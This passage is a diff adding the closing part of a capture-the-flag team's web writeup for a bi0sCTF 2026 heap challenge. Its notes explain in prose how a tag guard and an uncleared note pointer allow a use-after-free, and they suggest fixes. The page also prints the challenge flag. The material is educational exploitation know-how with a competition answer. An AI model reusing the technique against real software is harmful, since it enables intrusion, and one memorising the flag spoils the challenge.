+<li>The tag&#39;s real defect is conceptual: it identifies a slot (an address), not an
+allocation. Even without the four-bit wraparound, any stale handle whose tag happens to
+agree with the slot is accepted, so the guard only raises the cost of a use-after-free
+rather than preventing one. The sixteen-free cycle is the deterministic way to make it
+agree.</li>
+<li><code>delete_note</code> leaving <code>notes[idx]</code> non-NULL is the other half. Clearing the handle on
+free, or keying the tag to the allocation and not the address, would have killed this.</li>
+<li><code>sync</code> is a one-shot (<code>synced</code> guard), so the copy-the-flag primitive is available
+exactly once per connection. That is enough; there is no need to re-trigger it.</li>
+</ul>
+
+      </div>
+
+      <section class="flagbox" id="flag-sec" aria-labelledby="flag-h">
+        <h2 class="sech" id="flag-h">Flag</h2>
+        <p class="muted small">Hidden until you ask for it, so reading the writeup does not spoil the answer.</p>
+        <div class="flagrow">
+          <button class="btn btn-primary" type="button" id="reveal">Reveal flag</button>
+          <code class="flagval" id="flagval" hidden>bi0sctf{kSMfyrb+a3cS9sTfKkfoww==}</code>
+          <button class="btn btn-ghost" type="button" id="copy" hidden>Copy flag</button>
+        </div>
+        <details class="flag-fallback"><summary>Show the flag</summary><code class="flagval">bi0sctf{kSMfyrb+a3cS9sTfKkfoww==}</code></details>
+      </section>
+
+      <section class="related" aria-labelledby="rel-h">
+          <h2 class="sech" id="rel-h">Related writeups</h2>
+          <div class="frame"><ul class="wlist">
+            <li><a href="the-last-calling-convention.html"><span class="wt">The Last Calling Convention</span><span class="ws">SysV ABI logic quiz over a socket</span><span class="wb">No binary at all - a per-connection oracle hands out a randomised calling-convention declaration and nine captured traces; classifying the healthy, clobbered and misaligned ones correctly earns the flag.</span><span class="wm">Pwn, RedReaper Qualification 2026</span></a></li>
+            <li><a href="compiler-i-barely-know-her.html"><span class="wt">compiler? I barely know her!</span><span class="ws">an LLVM pass deletes a check</span><span class="wb">A toy compiler's LLVM pass folds a 16-bit overflow check to false, so a forged array length passes bounds checks and overwrites a registered function pointer with win().</span><span class="wm">Pwn, h4ckc0n 2026</span></a></li>
+            <li><a href="candy-shop-overflow.html"><span class="wt">Candy Shop Overflow</span><span class="ws">signed 32-bit overflow flips an afford check</span><span class="wb">A shop's 'can you afford this' check multiplies price by quantity into a 32-bit int; an overflow to a negative total adds billions of coins instead of charging anything.</span><span class="wm">Pwn, L3m0n CTF 2026</span></a></li>
+          </ul></div>
+        </section>
+      <nav class="pn" aria-label="More from bi0sCTF 2026">
+          <a href="clash-bandit.html"><span>Previous</span><b>Clash Bandit</b></a>
+          <a href="elven-golfing.html"><span>Next</span><b>Elven-Golfing</b></a>
+        </nav>
+    </article>
+
+    <aside class="rail" aria-label="Writeup tools">
+      <div class="rail-box spoil-box">
+        <fieldset class="spoil">
+          <legend>How much to show</legend>
+          <div class="seg">
+            <label><input type="radio" name="lvl" value="none">None</label>
+            <label><input type="radio" name="lvl" value="hints" checked>Hints</label>
+            <label><input type="radio" name="lvl" value="all">Everything</label>
+          </div>
+          <p class="meta" id="lvlHelp" aria-live="polite"></p>
+        </fieldset>
+      </div>
+      <nav class="rail-box tocbox" aria-labelledby="toc-h">
+        <h2 id="toc-h">On this page</h2>
+        <ul class="toc">
+            <li><a href="#tldr">TL;DR</a></li>
+            <li><a href="#summary">Summary</a></li>
+            <li><a href="#recon">Recon</a></li>
+            <li><a href="#the-allocator-and-its-guard">The allocator and its guard</a></li>
+            <li><a href="#the-bug">The bug</a></li>
+            <li><a href="#dead-ends">Dead ends</a></li>
+            <li><a href="#exploit">Exploit</a></li>
+            <li><a href="#notes">Notes</a></li>
+            <li><a href="#flag-sec">Flag</a></li>
+          </ul>
+      </nav>
+    </aside>
+  </div>
+  </div>
+</main>
+
+<footer class="foot">
+  <div class="wrap">
+    <div>
+      <a href="../index.html" class="foot-brand"><img src="../images/brand/logo-96.webp" alt="" width="28" height="28" />NxT_CTFs</a>
+      <p>A team built around curiosity, persistence, and the occasional 3am breakthrough.</p>
+    </div>
+    <div class="foot-links">
+      <a href="https://discord.gg/AnmfSNMvS" target="_blank" rel="noopener noreferrer">Discord</a>
+      <a href="https://github.com/HappyCPPD/NxT-s-Team-Library" target="_blank" rel="noopener noreferrer">GitHub</a>
+      <a href="https://ctftime.org/team/442864" target="_blank" rel="noopener noreferrer">CTFtime</a>
+    </div>
+    <div class="foot-bottom">
+      <span>&copy; 2026 NxT_CTFs. Break things. Capture flags.</span>
+      
+    </div>
+  </div>
+</footer>
+
+<script src="../js/script.js?v=e6b95de2" defer></script>
+<script src="../js/writeup.js?v=6e543b59" defer></script>
+</body>
+</html>
